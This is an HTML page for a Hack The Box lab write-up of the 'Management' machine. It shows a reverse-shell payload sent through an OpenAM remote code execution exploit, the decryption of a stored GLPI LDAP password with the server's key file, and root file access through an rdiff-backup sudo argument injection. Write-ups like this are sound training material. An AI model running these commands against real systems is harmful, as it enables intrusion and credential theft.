@@ -1,0 +1,160 @@
+<!DOCTYPE html>
+<html lang="en" class="dark scroll-smooth">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>HTB: Management — Writeup | 0xOGH</title>
+
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700;800&family=JetBrains+Mono:wght@400;500;600;700&display=swap" rel="stylesheet" />
+
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      darkMode: 'class',
+      theme: {
+        extend: {
+          fontFamily: {
+            sans: ['Inter', 'sans-serif'],
+            mono: ['JetBrains Mono', 'monospace']
+          }
+        }
+      }
+    };
+  </script>
+
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/atom-one-dark.min.css" />
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+
+  <link rel="stylesheet" href="../assets/css/style.css" />
+</head>
+<body class="antialiased selection:bg-emerald-500/30 selection:text-emerald-200 min-h-screen flex flex-col">
+
+  <!-- Image Lightbox Modal -->
+  <div id="image-lightbox" onclick="closeLightbox()" class="fixed inset-0 z-50 hidden bg-black/90 backdrop-blur-sm flex items-center justify-center p-4 cursor-zoom-out">
+    <img id="lightbox-img" src="" alt="Screenshot" class="max-w-full max-h-[92vh] rounded-xl border border-slate-700 shadow-2xl" />
+  </div>
+
+  <!-- Navigation Header -->
+  <header class="sticky top-0 z-40 border-b border-slate-800/80 bg-[#090d16]/85 backdrop-blur-md">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8">
+      <div class="flex items-center justify-between h-16">
+        <a href="../index.html" class="flex items-center gap-2.5 group">
+          <div class="w-9 h-9 rounded-lg bg-emerald-500/10 border border-emerald-500/30 flex items-center justify-center text-emerald-400 font-mono font-bold group-hover:bg-emerald-500/20 transition">
+            &gt;_
+          </div>
+          <div>
+            <span class="font-mono font-bold text-slate-100 tracking-tight text-base sm:text-lg">0xOGH</span>
+            <span class="hidden md:inline-block text-xs font-mono text-emerald-400 ml-2 px-2 py-0.5 rounded-full bg-emerald-500/10 border border-emerald-500/20">
+              root@0xOGH:~#
+            </span>
+          </div>
+        </a>
+
+        <nav class="hidden md:flex items-center gap-6 text-sm font-medium text-slate-300">
+          <a href="../index.html#skills" class="hover:text-emerald-400 transition">Skills &amp; Arsenal</a>
+          <a href="../writeups.html" class="text-emerald-400 font-semibold transition flex items-center gap-1.5">
+            Writeups
+            <span id="nav-writeup-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-emerald-500/15 text-emerald-400 border border-emerald-500/30 rounded-md">0</span>
+          </a>
+          <a href="../index.html#blog" class="hover:text-cyan-400 transition flex items-center gap-1.5">
+            Blog &amp; Research
+            <span id="nav-blog-count" class="text-[11px] font-mono px-1.5 py-0.2 bg-slate-800 text-cyan-400 rounded-md">0</span>
+          </a>
+          <a href="../index.html#contact" class="hover:text-emerald-400 transition">Contact</a>
+        </nav>
+
+        <button id="mobile-menu-btn" onclick="toggleMobileMenu()" class="md:hidden p-2 rounded-lg text-slate-300 hover:bg-slate-800 border border-slate-800" aria-label="Toggle Menu">
+          <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M4 6h16M4 12h16M4 18h16"/></svg>
+        </button>
+      </div>
+
+      <div id="mobile-menu" class="hidden md:hidden pb-4 pt-2 border-t border-slate-800/80 space-y-2">
+        <a href="../index.html#skills" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Skills &amp; Arsenal</a>
+        <a href="../writeups.html" class="block px-3 py-2 rounded-lg text-sm text-emerald-400 font-semibold bg-slate-900">CTF &amp; Lab Writeups</a>
+        <a href="../index.html#blog" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Security Blog</a>
+        <a href="../index.html#contact" class="block px-3 py-2 rounded-lg text-sm text-slate-300 hover:bg-slate-800">Contact &amp; Socials</a>
+      </div>
+    </div>
+  </header>
+
+  <main class="flex-1 py-10 sm:py-14">
+    <div class="max-w-4xl mx-auto px-4 sm:px-6 lg:px-8">
+
+      <div class="mb-6 flex items-center justify-between">
+        <a href="../writeups.html" class="inline-flex items-center gap-2 text-xs font-mono text-slate-400 hover:text-emerald-400 transition">
+          <span>&larr; Back to All Writeups</span>
+        </a>
+        <span class="text-xs font-mono text-slate-500">Click any screenshot to zoom</span>
+      </div>
+
+      <article class="rounded-2xl bg-[#0f172a]/90 border border-slate-800 shadow-2xl overflow-hidden">
+        <div class="px-6 sm:px-10 pt-8 pb-6 border-b border-slate-800/80 bg-slate-900/40">
+          <div class="flex flex-wrap items-center gap-2.5 mb-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-lime-500/10 text-lime-400 border border-lime-500/30">
+              Hack The Box
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono font-semibold bg-slate-800 text-amber-400">
+              ● Medium
+            </span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-cyan-400 border border-slate-800">
+              Linux
+            </span>
+          </div>
+
+          <h1 class="text-2xl sm:text-4xl font-extrabold text-white leading-tight">
+            Management &ndash; (HackTheBox)
+          </h1>
+
+          <div class="flex flex-wrap items-center gap-3 mt-4 text-xs font-mono text-slate-400">
+            <span>2026-12-04</span>
+            <span>•</span>
+            <span>8 min read</span>
+            <span>•</span>
+            <span>Author: 0xOGH</span>
+          </div>
+
+          <div class="flex flex-wrap gap-2 mt-4">
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Linux</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#CVE-2026-33439</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#Web-Exploitation</span>
+            <span class="px-2.5 py-1 rounded-md text-xs font-mono bg-slate-950 text-emerald-400 border border-slate-800">#PrivEsc</span>
+          </div>
+        </div>
+
+        <div id="article-content" class="px-6 sm:px-10 py-8 markdown-body">
+<figure id="42ca9aee-de73-806e-8dae-c053f43823dd" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/0*M9d5OV5K3qGLgKG_.png" dir="ltr"><img src="https://miro.medium.com/v2/resize:fit:742/0*M9d5OV5K3qGLgKG_.png"/></figure><p id="42ca9aee-de73-8094-9149-ef6d7bf9785f" class="" dir="auto">Hello again! Welcome to another machine walkthrough.</p><p id="42ca9aee-de73-8078-ab35-d87556eb8a13" class="" dir="auto">In this episode, we’ll explore a new target, starting with reconnaissance and enumeration, then moving toward initial access and privilege escalation until we obtain both the user and root flags.</p><p id="42ca9aee-de73-808d-90b8-c4bdb704eada" class="" dir="auto">Let’s get started!</p><p id="42ca9aee-de73-80bd-b5eb-dea4e54ac07a" class="" dir="auto">First, I ran an Nmap scan to identify the open ports and services running on the target machine.</p><pre id="42ca9aee-de73-805a-80ab-d726a871038e" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">sudo nmap -sC -sV -Pn &lt;machine-ip&gt;</code></pre><figure id="42ca9aee-de73-8088-a7b7-dea052389b7e" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*xTinI0SaQAcmtLl423thEA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*xTinI0SaQAcmtLl423thEA.png"/></figure><p id="42ca9aee-de73-806f-a097-e4519731fb96" class="" dir="auto">After adding the domain to the <code>/etc/hosts</code> file, I accessed the website to explore its functionality and look for interesting points in the source code that could help identify potential vulnerabilities.</p><figure id="42ca9aee-de73-80f6-bc2d-f57b7352f9fc" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*sflmKr004d0S8DePqOOCgw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*sflmKr004d0S8DePqOOCgw.png"/></figure><p id="42ca9aee-de73-800b-9bb1-e26aec1f1cab" class="" dir="auto">After clicking on <strong>Client Login</strong>, I noticed that it redirected me to another subdomain. Let’s add this subdomain to the <code>/etc/hosts</code> file and see what we can find there.</p><figure id="42ca9aee-de73-80d5-8565-f28cd288094c" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*e1cFo-2URWq6SaBBCGNHDA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*e1cFo-2URWq6SaBBCGNHDA.png"/></figure><figure id="42ca9aee-de73-80dc-b2dd-d38c81baeee0" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*bGO8Rd_1aGSwv_8YPQX7Qw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*bGO8Rd_1aGSwv_8YPQX7Qw.png"/></figure><p id="42ca9aee-de73-804d-8b7e-e8084ca8db2d" class="" dir="auto">I found an OpenAM login page. I started looking for its version to check for known vulnerabilities. During my research, I found a CVE that could potentially allow remote code execution (RCE).</p><figure id="42ca9aee-de73-80dd-89d6-fc454c0a080e" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*oJQaFR0hfsuBjG6S0bXCHA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*oJQaFR0hfsuBjG6S0bXCHA.png"/></figure><figure id="42ca9aee-de73-8079-8d57-d25d7c022412" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*hi9yw3fSn4kESnB7mMHlmw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*hi9yw3fSn4kESnB7mMHlmw.png"/></figure><blockquote id="42ca9aee-de73-80ea-ac33-d8fcf9527265" class="" dir="auto"><em><a href="https://github.com/infernosalex/CVE-2026-33439-Python-PoC">https://github.com/infernosalex/CVE-2026-33439-Python-PoC</a></em></blockquote><p id="42ca9aee-de73-8018-94b0-e81c47894327" class="" dir="auto">After running the exploit successfully, I obtained a shell on the target machine as the <code>openam</code> user.</p><pre id="42ca9aee-de73-8061-8160-e566d1ecd69d" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">python3 exploit.py --url https://sso.management.htb/openam/ui/PWResetUserValidation &#x27;rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2&gt;&amp;1 | nc &lt;your-ip&gt; &lt;your /tmp/f&#x27;</code></pre><figure id="42ca9aee-de73-8001-b63e-d702ad848c6c" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*xb3lYj7biSBeXCQcqQDHIg.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*xb3lYj7biSBeXCQcqQDHIg.png"/></figure><p id="42ca9aee-de73-80ad-af76-d1e1ef475eb5" class="" dir="auto">Next, let’s upgrade our shell to a more stable and interactive one using Python.</p><pre id="42ca9aee-de73-8074-bfbe-fa732ae7c676" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">python3 -c &#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;</code></pre><figure id="42ca9aee-de73-800b-aa96-e622d16cef7c" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*M_78T2SkVOg3Oe9xcJuTcQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*M_78T2SkVOg3Oe9xcJuTcQ.png"/></figure><p id="42ca9aee-de73-808d-8c12-f83166245f50" class="" dir="auto">I tried to access the user flag, but I got a <strong>Permission Denied</strong> error. Therefore, I started enumerating the machine to find useful information that could help me escalate my privileges.</p><figure id="42ca9aee-de73-802e-b86d-f7a962a8b347" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:514/1*bd-CJwH5uTdvbAApg3Bsgg.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:514/1*bd-CJwH5uTdvbAApg3Bsgg.png"/></figure><p id="42ca9aee-de73-803c-ac21-c4e4185ddec0" class="" dir="auto">Next, I uploaded <strong>LinPEAS</strong> to the <code>/tmp</code> directory on the target machine to automate the enumeration process. It helps identify useful information about running services, system configurations, file permissions, and potential privilege escalation paths.</p><figure id="42ca9aee-de73-802e-8c75-e2f78d078706" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*iWqJH8QSrj8rys9ymMxg7w.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*iWqJH8QSrj8rys9ymMxg7w.png"/></figure><p id="42ca9aee-de73-8040-bbb8-dbea39a3df51" class="" dir="auto">I gave the LinPEAS script execute permissions and then ran it to start the enumeration process.</p><pre id="42ca9aee-de73-8078-9a71-cb1436accd81" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">chmod +x linpeas.sh
+./linpeas.sh</code></pre><figure id="42ca9aee-de73-8047-818f-e656b822613b" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*rZM4sDvJXaYkR2ppzHthxA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*rZM4sDvJXaYkR2ppzHthxA.png"/></figure><p id="42ca9aee-de73-8027-98a7-c6a40fc56225" class="" dir="auto">While reviewing the LinPEAS output, I found some interesting information, including a service listening locally on port <code>3306</code> and hardcoded credentials that might help us move further.</p><p id="42ca9aee-de73-803a-8ac2-eaad98759044" class="" dir="auto">I opened the file containing the credentials and found the GLPI database name, along with its username and password.</p><figure id="42ca9aee-de73-80e6-ba36-f396ac20ae17" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*MfTSlcNEMtD80w7PaGgJog.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*MfTSlcNEMtD80w7PaGgJog.png"/></figure><p id="42ca9aee-de73-803f-a466-c3d9fc89018b" class="" dir="auto">I used the following command to connect to the database:</p><pre id="42ca9aee-de73-800b-9cdd-dea429bdca14" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">mysql -h localhost -u &#x27;glpi&#x27;</code></pre><figure id="42ca9aee-de73-80e7-b537-d9471f411773" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*gsu6AONS1VAsX4vf4yOHOg.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*gsu6AONS1VAsX4vf4yOHOg.png"/></figure><p id="42ca9aee-de73-80f9-b7a5-d0e15fecffbc" class="" dir="auto">After connecting to the database, I started enumerating the available databases using the following SQL query:</p><pre id="42ca9aee-de73-804c-84e1-c9ecbd94e5e5" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">show databases;</code></pre><pre id="42ca9aee-de73-80b1-a2cb-caca6e7747a2" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">use glpidb;</code></pre><pre id="42ca9aee-de73-8091-8fe4-e142425e75ec" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">show tables;</code></pre><figure id="42ca9aee-de73-80b3-ac48-f7dd1f5c1913" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*uY0N5pZd0zP44p56nqxGlA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*uY0N5pZd0zP44p56nqxGlA.png"/></figure><p id="42ca9aee-de73-8067-bb2a-cd35b2a65f01" class="" dir="auto">Inside the <code>glpi</code> database, I found several interesting tables, including <code>glpi_users</code>, <code>glpi_authldaps</code>, <code>glpi_authmails</code>, and <code>glpi_mailcollectors</code>. These tables could contain useful authentication information and credentials, so I decided to investigate them further.</p><figure id="42ca9aee-de73-8086-b6eb-f07e08abe0f2" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*rW6igvHqzqwRSa_E6KVQkA.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*rW6igvHqzqwRSa_E6KVQkA.png"/></figure><p id="42ca9aee-de73-80f6-8183-f5571194af18" class="" dir="auto">I used the <code>DESCRIBE</code> statement to inspect the structure of the <code>glpi_authldaps</code> table and identify its columns, which could help us locate useful authentication information.</p><pre id="42ca9aee-de73-806d-b649-f6b02d16371d" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">describe glpi_authldaps;</code></pre><figure id="42ca9aee-de73-8000-8fac-f76b494a438d" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*lTTUrSJQD-Gf4CoKkwgx8A.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*lTTUrSJQD-Gf4CoKkwgx8A.png"/></figure><p id="42ca9aee-de73-808b-8f1d-e988485597aa" class="" dir="auto">While inspecting the table, I found a management account that could be useful for further enumeration.</p><pre id="42ca9aee-de73-8067-9b63-f45cc1f0609f" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">select id , name ,rootdn_passwd from glpi_authldaps ;</code></pre><figure id="42ca9aee-de73-800f-b7ae-ff7f4a96fda0" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*WZUMPQA7SNSFC1Kq_Jo7sQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*WZUMPQA7SNSFC1Kq_Jo7sQ.png"/></figure><p id="42ca9aee-de73-8000-a647-c8ca5c71ff6b" class="" dir="auto">At this point, I needed to recover the management account’s password. Initially, the stored value looked like Base64, but decoding it did not reveal a readable password.</p><p id="42ca9aee-de73-80fe-af45-d0a4272b955c" class="" dir="auto">After further analysis, I discovered that GLPI 10.x uses <strong>Libsodium’s XChaCha20-Poly1305</strong> encryption through its <code>sodiumEncrypt</code> functionality.</p><p id="42ca9aee-de73-80a2-b9a8-d352480bd651" class="" dir="auto">The decoded 52-byte blob consists of:</p><ul id="42ca9aee-de73-80e6-96b1-f0747c7c1369" class="bulleted-list" dir="auto"><li style="list-style-type:disc"><strong>24 bytes:</strong> Nonce</li></ul><ul id="42ca9aee-de73-8069-b076-cbdcdeae8fc9" class="bulleted-list" dir="auto"><li style="list-style-type:disc"><strong>28 bytes:</strong> Ciphertext and authentication tag (MAC)</li></ul><p id="42ca9aee-de73-80be-91b9-e4e692198cd8" class="" dir="auto">This means the password is encrypted, not simply Base64-encoded. To decrypt it, we need the correct encryption key used by GLPI.</p><blockquote id="42ca9aee-de73-8065-a7c0-c3c98b0c8e6a" class="" dir="auto"><em><a href="https://github.com/glpi-project/glpi/blob/11.0/bugfixes/src/GLPIKey.php">https://github.com/glpi-project/glpi/blob/11.0/bugfixes/src/GLPIKey.php</a></em></blockquote><figure id="42ca9aee-de73-809a-bb68-cf214d2f7583" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:713/1*90rElj19ZA08W6b5HCIu-A.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:713/1*90rElj19ZA08W6b5HCIu-A.png"/></figure><p id="42ca9aee-de73-8058-806a-fba8f4050c6a" class="" dir="auto">Next, I searched the GLPI files for the encryption key using the <code>find</code> command, hoping to locate the key required to decrypt the stored password.</p><pre id="42ca9aee-de73-8000-9d23-e0e7f053d536" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">find / -name &#x27;glpicrypt.key&#x27; 2&gt;/dev/null</code></pre><figure id="42ca9aee-de73-80bc-8bda-e68ff6500d2b" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*-M3lfx_bJ-tV70f88zuvgw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*-M3lfx_bJ-tV70f88zuvgw.png"/></figure><p id="42ca9aee-de73-80c7-859b-db440f4166ac" class="" dir="auto">I found the encryption key inside <code>/opt/glpi/config/</code>. Next, I&#x27;ll use this key with a custom script to decrypt the stored password and recover its plaintext value.</p><pre id="42ca9aee-de73-80d9-8a46-eadd60dbd8e8" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">php -r &quot;
+\$key = file_get_contents(&#x27;/opt/glpi/config/glpicrypt.key&#x27;);
+\$ciphertext = base64_decode(&#x27;avrqW65aZWKzLAKWhPxZGn1eLj3yYAnwUp08mEazsJUWfI5cqbaP6vM12w0p/ykpmyO3Pw==&#x27;);
+\$nonce = substr(\$ciphertext, 0, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+\$data  = substr(\$ciphertext, SODIUM_CRYPTO_AEAD_XCHACHA20POLY1305_IETF_NPUBBYTES);
+\$plain = sodium_crypto_aead_xchacha20poly1305_ietf_decrypt(\$data, \$nonce, \$nonce, \$key);
+echo \$plain . PHP_EOL;
+&quot;</code></pre><p id="42ca9aee-de73-80cf-931f-c61f3060d152" class="" dir="auto">After running the script, it successfully decrypted the stored password and returned its plaintext value.</p><figure id="42ca9aee-de73-80b4-b903-d7416dd371e8" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*tK-r6G2xWidQKg4cPPyiWw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*tK-r6G2xWidQKg4cPPyiWw.png"/></figure><p id="42ca9aee-de73-803e-be2e-d9c2cdbc2c1e" class="" dir="auto">Next, I used the recovered password to switch to the <code>owen</code> user. After successfully logging in, I was able to access the user flag.</p><pre id="42ca9aee-de73-80ec-bd58-f38d604e3e84" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">su owen</code></pre><figure id="42ca9aee-de73-80b9-af6a-fd67a34a9f12" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*mUk_Zkvokmu7TNEfv2VN8w.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*mUk_Zkvokmu7TNEfv2VN8w.png"/></figure><figure id="42ca9aee-de73-805c-8add-cd902452f625" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:639/1*IpKlSk3hHMz0DoVx-u2dlQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:639/1*IpKlSk3hHMz0DoVx-u2dlQ.png"/></figure><p id="42ca9aee-de73-8069-9721-d5d7dbeff3bc" class="" dir="auto">Now that we have the user flag, let’s continue enumerating the machine to find a possible privilege escalation path and obtain the root flag.</p><p id="42ca9aee-de73-8074-bea6-c1344e1387e5" class="" dir="auto">I ran <code>sudo -l</code> to check which commands the current user is allowed to execute with elevated privileges and look for a possible path to root.</p><pre id="42ca9aee-de73-807a-95f4-de9f6f5f3461" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">sudo -l</code></pre><figure id="42ca9aee-de73-80c2-9438-d3d49db5d46b" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*y_Uk4vN_7plIXzZW3YcHZw.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*y_Uk4vN_7plIXzZW3YcHZw.png"/></figure><p id="42ca9aee-de73-8085-b6e6-f99638211a2c" class="" dir="auto">The <code>sudo -l</code> output revealed a potential <strong>argument injection vulnerability</strong> in the backup tool. The <code>owen</code> user can execute <code>rdiff-backup</code> as root with additional arguments (<code>*</code>).</p><p id="42ca9aee-de73-8000-a1c1-e19231e10547" class="" dir="auto">By injecting extra arguments, we may be able to override the intended <code>/opt/backup</code> path restriction. Although the server runs in read-only mode, this may still allow us to read files from <code>/root</code>.</p><p id="42ca9aee-de73-80ef-ac68-e64513052149" class="" dir="auto">Let’s try to back up the <code>/root</code> directory and save its contents in <code>/tmp</code> so we can retrieve the root flag.</p><pre id="42ca9aee-de73-8079-b34d-ca5b5495dd3a" class="code code-wrap"><code style="white-space:pre-wrap;word-break:break-all">rdiff-backup --remote-schema &quot;sudo /usr/bin/rdiff-backup --server --restrict-path /opt/backup --restrict-mode read-only --restrict-path %s&quot; backup /::/root /tmp/root_backup</code></pre><p id="42ca9aee-de73-80ce-8560-d03b38d30aa3" class="" dir="auto">To exploit this misconfiguration, I used the following <code>rdiff-backup</code> command to access the <code>/root</code> directory and copy its contents into <code>/tmp/root_backup</code>.</p><figure id="42ca9aee-de73-80e2-b7e6-fc1c0d4ecb84" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*moDs_Dp1xDmmxF4chjnNjQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*moDs_Dp1xDmmxF4chjnNjQ.png"/></figure><p id="42ca9aee-de73-8022-a219-d5fb0514b4e9" class="" dir="auto">After successfully backing up the contents <code>/root</code> into <code>/tmp</code>, I was able to access the root directory&#x27;s contents and retrieve the <strong>root flag</strong>.</p><figure id="42ca9aee-de73-80c4-b4a0-dfd6b501c57e" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:742/1*bTWA9eGv1GatdUKR-rl1aQ.png" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:742/1*bTWA9eGv1GatdUKR-rl1aQ.png"/></figure><p id="42ca9aee-de73-80b4-96cc-edabf0db32d5" class="" dir="auto">That’s it! We successfully compromised the machine and obtained both the user and root flags.</p><figure id="42ca9aee-de73-80c4-8beb-dbc091fd96fb" class="image" data-notion-image="https://miro.medium.com/v2/resize:fit:403/1*Vw2WCI2M0arh6fHA4RUkcQ.gif" dir="ltr"><img loading="lazy" src="https://miro.medium.com/v2/resize:fit:403/1*Vw2WCI2M0arh6fHA4RUkcQ.gif"/></figure><p id="42ca9aee-de73-8099-8cfc-d9a235f66da3" class="" dir="auto">Thanks for following along! See you in the next machine walkthrough. If you have any feedback or notice any mistakes, feel free to let me know.</p>
+        </div>
+      </article>
+
+      <div class="mt-8 flex items-center justify-between">
+        <a href="../writeups.html" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-emerald-500/50 hover:text-emerald-400 transition">
+          &larr; All Writeups
+        </a>
+        <a href="#top" onclick="window.scrollTo({top:0,behavior:'smooth'});return false;" class="px-4 py-2.5 rounded-xl text-xs font-mono bg-slate-900 border border-slate-800 text-slate-300 hover:border-cyan-500/50 hover:text-cyan-400 transition">
+          &uarr; Back to Top
+        </a>
+      </div>
+    </div>
+  </main>
+
+  <footer class="border-t border-slate-800/80 py-8 bg-[#070a11]">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-slate-500 font-mono">
+      <div>&copy; <span id="year"></span> 0xOGH. Built for Offensive Security &amp; Research.</div>
+      <a href="../writeups.html" class="hover:text-emerald-400 transition">Writeups Archive</a>
+    </div>
+  </footer>
+
+  <script src="../assets/js/data.js"></script>
+  <script src="../assets/js/main.js"></script>
+</body>
+</html>
